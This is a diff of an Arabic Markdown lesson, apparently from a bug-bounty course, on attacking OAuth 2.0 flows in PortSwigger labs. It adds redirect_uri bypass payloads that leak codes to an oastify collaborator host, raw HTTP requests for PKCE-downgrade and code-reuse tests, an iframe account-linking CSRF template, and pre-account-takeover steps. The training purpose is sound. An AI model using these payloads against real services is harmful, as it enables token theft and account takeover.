@@ -82,10 +82,44 @@ sequenceDiagram
 - راجع المعاملات التالية في الطلبات: `response_type` (هل يظهر `token` القديم؟)، `redirect_uri`، `state`، `code_challenge` (`PKCE`)، و`scope`.
 - تحقق من مطابقة `redirect_uri` حرفيًا على بيئة التدريب (لا ترسل رموز تفويض إلى نطاقات غير مملوكة لك!).
 
-## خطوات التطبيق العملية
+## خطوات التطبيق العملية وطلبات `HTTP` الخام (`LAB-012` — `PortSwigger`)
 
-1. أكمل الدروس التمهيدية لقسم `OAuth 2.0` على `PortSwigger Academy` (`LAB-012`).
-2. ارسم مخططًا لتطبيق `OAuth` مصرح لك بدراسته وحدد مواضع التحقق من: `Exact redirect_uri` و`state` و`PKCE` و`nonce` و`email_verified`.
+1. حلّ مختبرات `OAuth` المحددة في [LAB-012](../../../02_labs/remote/LAB-012/brief.md) (`Solved`): `Authentication bypass via OAuth implicit flow` ← `Forced OAuth profile linking` ← `OAuth account hijacking via redirect_uri` ← `Stealing OAuth access tokens via an open redirect`.
+2. **مصفوفة تجاوز `redirect_uri` وسرقة `code`/`token` خامًا في `Repeater`:**
+
+| النمط | مثال `redirect_uri` للاختبار | الفرضية التي يختبرها |
+|---|---|---|
+| مطابقة بادئة (`startsWith`) | `https://client.invalid.canary.oastify.com/cb` | قبول نطاق يبدأ باسم العميل |
+| تباين المحلل (`Parser Trick`) | `https://canary.oastify.com@client.invalid/cb` أو `client.invalid\.canary.oastify.com` | اختلاف `urlparse` عن المتصفح |
+| اجتياز مسار مع `Open Redirect` | `https://client.invalid/callback/../../goto?next=https://canary.oastify.com` | تسريب `code` عبر `Referer` أو `fragment` |
+| حقن معلمة `Path/Fragment` | `https://client.invalid/cb?next=https://canary.oastify.com` أو `#@canary` | بقاء `#token` عبر إعادة التوجيه في `Implicit Flow` |
+
+```http
+# 1) فحص قبول Implicit Flow أو حذف PKCE في طلب البدء:
+GET /auth?client_id=xyz&redirect_uri=https://client.invalid/callback/../../open-redirect?next=https://canary.invalid&response_type=code&scope=openid+profile HTTP/1.1
+Host: oauth-server.invalid
+
+# 2) اختبار سباق استخدام Authorization Code مرتين بالتوازي (Turbo Intruder):
+POST /token HTTP/1.1
+Host: oauth-server.invalid
+Content-Type: application/x-www-form-urlencoded
+
+grant_type=authorization_code&code=ONCE_CODE&redirect_uri=https://client.invalid/callback&client_id=xyz
+```
+
+3. **قالب `Account Linking CSRF` جاهز للاختبار في `Exploit Server` (عند غياب `state` في `/oauth-linking`):**
+
+```html
+<!-- افتحه بحساب الضحية التجريبي بعد توليد code خاص بحسابك الثاني دون إتمام استبداله! -->
+<iframe src="https://LAB_HOST.web-security-academy.net/oauth-linking?code=ATTACKER_UNUSED_CODE"></iframe>
+```
+
+4. **فحص `Pre-Account Takeover` و`PKCE Downgrade`:**
+   - **Pre-ATO:** سجّل حسابًا محليًا ببريد `victim-test@your-domain.invalid` **دون تفعيله**، ثم حاول الدخول بـ `OAuth/Google` لنفس البريد؛ إن دُمجا دون إبطال كلمة المرور المحلية فالتطبيق عرضة لـ `Pre-Account Takeover`.
+   - **PKCE Downgrade:** أرسل طلب `/auth` دون `code_challenge` أو أرسل `/token` دون `code_verifier` (أو بقيمة `code_challenge_method=plain`).
+   - **سلسلة `Implicit Fragment`:** عندما يعيد `/auth` `response_type=token`، يظل `#access_token=...` في المتصفح وينتقل عبر **`Open Redirect`** على نفس النطاق (أو صفحات `302` الداخلية)!
+5. **تقارير `HackerOne` حقيقية:** [Uber #397497](https://hackerone.com/reports/397497) · [Uber #206591](https://hackerone.com/reports/206591) · [Semrush #861940](https://hackerone.com/reports/861940) · [Pixiv #1861974](https://hackerone.com/reports/1861974) · [IBB #55140](https://hackerone.com/reports/55140).
+6. **مزلقة `Triage`:** غياب `state` في **`Login CSRF` وحده** قد يُغلق `Low/Informative` إن لم يثبت أثرًا حقيقيًا (مثل ربط حساب المهاجم بحساب الضحية — **`Account Linking CSRF`** — أو كشف بيانات يرفعها الضحية لحساب المهاجم!).
 
 ## المختبر ورابطه وطريقة تشغيله
 
@@ -116,4 +150,4 @@ sequenceDiagram
 
 ## شرط الإتقان القابل للقياس
 
-تُعد متقنًا لهذا الدرس إذا استطعت: (1) رسم تدفق `Authorization Code + PKCE` مع `state` و`nonce`، (2) سرد توصيات `RFC 9700` الخمس الرئيسية، (3) تشخيص عيب `redirect_uri` و`Account Linking`، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
+تُعد متقنًا لهذا الدرس (`Hunting-First`) إذا استطعت: (1) حلّ مختبرين على الأقل من **`OAuth`** في [LAB-012](../../../02_labs/remote/LAB-012/brief.md) (`Solved`) مع حفظ طلب `HTTP` الخام وكود الـ `PoC` (`redirect_uri` أو `Account Linking CSRF`)، (2) تطبيق مصفوفة `redirect_uri` + فحص `PKCE Downgrade` + `Pre-ATO` على حسابيك التجريبيين، (3) كتابة تقرير موجز يميّز بين `Login CSRF` منخفض الأثر و`Account Takeover` *(توصيات `RFC 9700` إضافة اختيارية +1)*، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
